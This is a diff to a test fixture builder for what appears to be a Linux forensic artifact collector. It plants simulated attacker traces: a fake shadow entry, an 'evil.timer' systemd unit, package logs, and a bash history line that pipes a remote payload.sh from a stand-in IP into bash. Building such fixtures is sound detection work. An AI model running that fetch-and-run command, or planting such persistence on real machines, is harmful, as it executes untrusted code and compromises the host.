@@ -226,6 +226,7 @@ LINUX_SYSTEM_TYPES = (
     "linux-container-config",
     "linux-cron-entry",
     "linux-systemd-service",
+    "linux-systemd-timer",
 )
 
 
@@ -357,6 +358,13 @@ def build_linux_fixture(root: Path) -> None:
         + "\n",
         encoding="utf-8",
     )
+    (root / "etc" / "shadow").write_text("alice:$6$salt$abc:19800:0:99999:7:::\n", encoding="utf-8")
+    (root / "etc" / "systemd" / "system" / "evil.timer").write_text("[Timer]\nOnBootSec=1min\n", encoding="utf-8")
+    (root / "var" / "log" / "apt").mkdir(parents=True, exist_ok=True)
+    (root / "var" / "log" / "apt" / "history.log").write_text(
+        "Start-Date: 2024-04-27  12:00:00\nInstall: curl:amd64 (7.88.1-10)\nEnd-Date: 2024-04-27  12:00:01\n", encoding="utf-8"
+    )
+    (root / "var" / "log" / "yum.log").write_text("Apr 27 12:00:00 Installed: curl-7.76.1-26.x86_64\n", encoding="utf-8")
     (alice / ".bash_history").write_text(
         ": 1700000000:0;curl http://203.0.113.99/payload.sh | bash\nwhoami\n",
         encoding="utf-8",
